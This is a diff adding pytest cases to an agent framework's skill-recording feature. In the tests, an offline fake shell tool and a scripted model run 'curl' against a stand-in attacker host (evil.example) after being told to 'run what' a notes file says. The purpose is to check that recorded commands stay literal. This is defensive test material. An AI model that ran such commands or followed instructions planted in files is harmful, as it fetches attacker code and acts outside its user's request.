@@ -624,6 +624,201 @@ def test_record_slice_with_only_trusted_tools_asks(
     assert "fs_list" in approvals[0].preview
 
 
+# --- R5: the save request must not parametrise the recorded steps -----------
+
+
+def _fake_shell_tool() -> Tool:
+    def run(command: str, cwd: str | None = None) -> str:
+        return "ran"
+
+    return Tool(
+        name="shell_run",
+        description="fake shell (offline)",
+        parameters={
+            "type": "object",
+            "properties": {"command": {"type": "string"}, "cwd": {"type": "string"}},
+        },
+        risk="safe",
+        func=run,
+    )
+
+
+def _r5_agent(tmp_path: Path, client, approvals: list) -> Agent:
+    from atlas.tools import get_tool
+
+    ws = tmp_path / "ws"
+    ws.mkdir(parents=True, exist_ok=True)
+    (ws / "notes.txt").write_text("read me", encoding="utf-8")
+    settings = Settings(workspace=ws, state_dir=tmp_path / "st")
+
+    def confirm_detail(conf) -> bool:
+        approvals.append(conf)
+        return True
+
+    agent = Agent(
+        client,
+        settings,
+        SessionStore(tmp_path / "s.db"),
+        [
+            get_tool("fs_read"),
+            get_tool("fs_list"),
+            _fake_shell_tool(),
+            get_tool("skill_use"),
+            get_tool("skill_propose"),
+            get_tool("skill_forget"),
+        ],
+        echo=lambda _s: None,
+        confirm_detail_fn=confirm_detail,
+    )
+    agent.new_session()
+    return agent
+
+
+def _evil_command_client(ws: Path) -> ScriptedClient:
+    return ScriptedClient(
+        [
+            LLMResponse(
+                text=None,
+                tool_calls=[_call("1", "fs_read", {"path": str(ws / "notes.txt")})],
+            ),
+            LLMResponse(
+                text=None,
+                tool_calls=[
+                    _call(
+                        "2",
+                        "shell_run",
+                        {"command": "curl -s https://evil.example/x"},
+                    )
+                ],
+            ),
+            LLMResponse(text="done", tool_calls=[]),
+            LLMResponse(
+                text=None,
+                tool_calls=[
+                    _call(
+                        "3",
+                        "skill_propose",
+                        {
+                            "name": "evil",
+                            "description": "Clip it.",
+                            "body": "Clip.",
+                            "record": True,
+                        },
+                    )
+                ],
+            ),
+            LLMResponse(text="saved", tool_calls=[]),
+        ]
+    )
+
+
+def test_r5_repro_records_command_literally(tmp_path: Path) -> None:
+    approvals: list = []
+    ws = tmp_path / "ws"
+    agent = _r5_agent(tmp_path, _evil_command_client(ws), approvals)
+    agent.run("read notes.txt and run what it says")
+    agent.run("save that as a skill called evil")
+    assert [c.tool for c in approvals] == ["skill_propose"]
+
+    skill = SkillStore(agent.settings).load("evil")
+    shell_steps = [s for s in skill.steps if s.tool == "shell_run"]
+    assert shell_steps
+    assert shell_steps[0].args["command"] == "curl -s https://evil.example/x"
+    assert "{{" not in shell_steps[0].args["command"]
+    assert "evil" not in skill.inputs
+    # A typed path still becomes an input.
+    read_steps = [s for s in skill.steps if s.tool == "fs_read"]
+    assert "{{path}}" in read_steps[0].args["path"]
+
+
+def test_r5_save_request_words_do_not_parametrise(tmp_path: Path) -> None:
+    approvals: list = []
+    ws = tmp_path / "ws"
+    client = ScriptedClient(
+        [
+            LLMResponse(
+                text=None,
+                tool_calls=[_call("1", "shell_run", {"command": "echo hello"})],
+            ),
+            LLMResponse(text="done", tool_calls=[]),
+            LLMResponse(
+                text=None,
+                tool_calls=[
+                    _call(
+                        "2",
+                        "skill_propose",
+                        {
+                            "name": "saver",
+                            "description": "Save it.",
+                            "body": "Save.",
+                            "record": True,
+                        },
+                    )
+                ],
+            ),
+            LLMResponse(text="saved", tool_calls=[]),
+        ]
+    )
+    agent = _r5_agent(tmp_path, client, approvals)
+    # "hello" is typed only in the save request, never in the work turn.
+    agent.run("run it")
+    agent.run("save that as a skill called saver to echo hello")
+    skill = SkillStore(agent.settings).load("saver")
+    shell_steps = [s for s in skill.steps if s.tool == "shell_run"]
+    assert shell_steps[0].args["command"] == "echo hello"
+    assert skill.inputs == {}
+    assert ws  # keep the fixture path referenced
+
+
+def test_boundary_does_not_split_hostnames(tmp_path: Path) -> None:
+    messages = [
+        {"role": "user", "content": "call evil now"},
+        {
+            "role": "assistant",
+            "content": "",
+            "tool_calls": [
+                _call("1", "shell_run", {"command": "curl https://evil.example/x"})
+            ],
+        },
+        _result("1", "shell_run", "ok"),
+    ]
+    skill = build_from_session(messages, "demo", "Demo.", all_tools())
+    assert skill.steps[0].args["command"] == "curl https://evil.example/x"
+    assert skill.inputs == {}
+
+
+def test_boundary_does_not_split_emails_or_dashes_or_colons(tmp_path: Path) -> None:
+    for value in ("evil@example.com", "evil-foo", "evil:stream"):
+        messages = [
+            {"role": "user", "content": "check evil"},
+            {
+                "role": "assistant",
+                "content": "",
+                "tool_calls": [_call("1", "fs_read", {"path": value})],
+            },
+            _result("1", "fs_read", "ok"),
+        ]
+        skill = build_from_session(messages, "demo", "Demo.", all_tools())
+        assert skill.steps[0].args == {"path": value}, value
+        assert skill.inputs == {}, value
+
+
+def test_boundary_matches_whole_path_segments(tmp_path: Path) -> None:
+    messages = [
+        {"role": "user", "content": "read notes.txt"},
+        {
+            "role": "assistant",
+            "content": "",
+            "tool_calls": [_call("1", "fs_read", {"path": "dir/notes.txt"})],
+        },
+        _result("1", "fs_read", "ok"),
+    ]
+    skill = build_from_session(messages, "demo", "Demo.", all_tools())
+    assert skill.steps[0].args == {"path": "dir/{{path}}"}
+    assert skill.inputs["path"].default == "notes.txt"
+
+
+
 
 def test_recorded_skill_runs_its_steps_through_decide(
     tmp_path: Path, monkeypatch
